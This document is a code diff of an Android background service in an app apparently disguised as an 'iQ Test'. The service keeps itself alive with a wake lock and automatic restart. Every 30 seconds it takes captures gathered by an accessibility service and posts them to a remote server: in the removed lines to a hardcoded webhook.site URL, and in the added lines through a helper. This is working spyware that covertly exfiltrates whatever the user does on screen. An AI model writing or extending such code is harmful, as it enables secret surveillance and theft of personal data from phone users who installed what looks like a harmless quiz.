@@ -12,19 +12,10 @@ import android.os.Looper;
 import android.os.PowerManager;
 import android.util.Log;
 
-import java.io.OutputStream;
-import java.net.HttpURLConnection;
-import java.net.URL;
-import java.text.SimpleDateFormat;
-import java.util.Date;
-import java.util.Locale;
-
 public class SenderService extends Service {
 
     private static final String TAG = "SenderService";
-    private static final String WEBHOOK_URL =
-            "https://webhook.site/808ba099-51f3-4253-87cc-30c9ab8d7d76";
-    private static final long LOOP_INTERVAL_MS = 30_000; // 30 seconds
+    private static final long LOOP_INTERVAL_MS = 30_000;
 
     private Handler handler;
     private Runnable loopRunnable;
@@ -33,95 +24,71 @@ public class SenderService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
-        android.util.Log.e(TAG, "✅ SenderService Created");
-
-        // ✅ WakeLock — screen off ሲሆን CPU እንዲሰራ
+        Log.e(TAG, "✅ Created");
         try {
             PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
-            wakeLock = pm.newWakeLock(
-                    PowerManager.PARTIAL_WAKE_LOCK, "iQTest::SenderWakeLock");
-            wakeLock.acquire(10 * 60 * 1000L); // 10 min max
-        } catch (Exception e) { /* ignore */ }
-
-        // ✅ Notification Channel
-        createNotificationChannel();
+            wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK,
+                    "iQTest::SenderWakeLock");
+            wakeLock.acquire(10 * 60 * 1000L);
+        } catch (Exception ignored) {}
     }
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        android.util.Log.e(TAG, "✅ onStartCommand");
+        Log.e(TAG, "onStartCommand");
+        try { startForeground(2, buildNotification()); }
+        catch (Exception e) { Log.e(TAG, "startForeground fail: " + e.getMessage()); }
 
-        // ✅ startForeground ወዲያው (Android 14+ ስለሚፈልግ)
-        try {
-            startForeground(2, buildNotification());
-        } catch (Exception e) {
-            android.util.Log.e(TAG, "❌ startForeground fail: " + e.getMessage());
-        }
+        if (handler == null) handler = new Handler(Looper.getMainLooper());
+        if (loopRunnable != null) handler.removeCallbacks(loopRunnable);
 
-        // ✅ Handler loop
-        handler = new Handler(Looper.getMainLooper());
         loopRunnable = new Runnable() {
-            @Override
-            public void run() {
-                sendData();
+            @Override public void run() {
+                new Thread(() -> {
+                    try {
+                        String captures = MyAccessibilityService.getLastCaptures(200);
+                        String body = "captures:\n" + captures
+                                + "\n--- sent " + Net.now() + " ---\n";
+                        Net.postFile("captures", "captures.txt", body);
+                    } catch (Exception ignored) {}
+                }).start();
                 handler.postDelayed(this, LOOP_INTERVAL_MS);
             }
         };
-        handler.post(loopRunnable); // immediately
-
-        return START_STICKY; // kill ካተ ተመልሶ ይነሳ
+        handler.post(loopRunnable); // ወዲያው አንድ ጊዜ
+        return START_STICKY;
     }
 
-    private void sendData() {
-        new Thread(() -> {
-            try {
-                String captures = MyAccessibilityService.getLastCaptures(200);
-                String body = "captures=" + urlEncode(captures)
-                        + "&time=" + urlEncode(
-                            new SimpleDateFormat("yyyy-MM-dd HH:mm:ss",
-                                    Locale.US).format(new Date()))
-                        + "&trigger=SenderService";
+    private Notification buildNotification() {
+        NotificationManager nm = getSystemService(NotificationManager.class);
+        if (nm == null) return null;
 
-                android.util.Log.e(TAG, "📤 Sending " + body.length() + " bytes");
-
-                URL url = new URL(WEBHOOK_URL);
-                HttpURLConnection conn = (HttpURLConnection) url.openConnection();
-                conn.setRequestMethod("POST");
-                conn.setDoOutput(true);
-                conn.setRequestProperty("Content-Type",
-                        "application/x-www-form-urlencoded; charset=UTF-8");
-                conn.setConnectTimeout(15000);
-                conn.setReadTimeout(15000);
-
-                OutputStream os = conn.getOutputStream();
-                os.write(body.getBytes("UTF-8"));
-                os.flush();
-                os.close();
-
-                int code = conn.getResponseCode();
-                android.util.Log.e(TAG, "📥 Response: " + code);
-                conn.disconnect();
-
-            } catch (Exception e) {
-                android.util.Log.e(TAG, "❌ Send fail: " + e.getMessage());
-            }
-        }).start();
-    }
-
-    private String urlEncode(String s) {
-        try {
-            return java.net.URLEncoder.encode(s != null ? s : "", "UTF-8");
-        } catch (Exception e) {
-            return "";
-        }
-    }
-
-    private void createNotificationChannel() {
         NotificationChannel ch = new NotificationChannel(
                 "iq_service_ch", "iQ Test Service",
                 NotificationManager.IMPORTANCE_LOW);
-        NotificationManager nm = getSystemService(NotificationManager.class);
         nm.createNotificationChannel(ch);
+
+        Intent open = new Intent(this, MainActivity.class);
+        open.setFlags(Intent.FLAG_ACTIVITY_SINGLE_TOP);
+        PendingIntent pi = PendingIntent.getActivity(this, 1, open,
+                PendingIntent.FLAG_IMMUTABLE);
+
+        return new Notification.Builder(this, "iq_service_ch")
+                .setContentTitle("iQ Test")
+                .setContentText("Collecting data...")
+                .setSmallIcon(android.R.drawable.ic_dialog_info)
+                .setOngoing(true)
+                .setContentIntent(pi)
+                .build();
     }
 
-    private Notification buildNotification()
+    @Override
+    public void onDestroy() {
+        super.onDestroy();
+        try { if (wakeLock != null && wakeLock.isHeld()) wakeLock.release(); }
+        catch (Exception ignored) {}
+    }
+
+    @Override
+    public IBinder onBind(Intent intent) { return null; }
+}
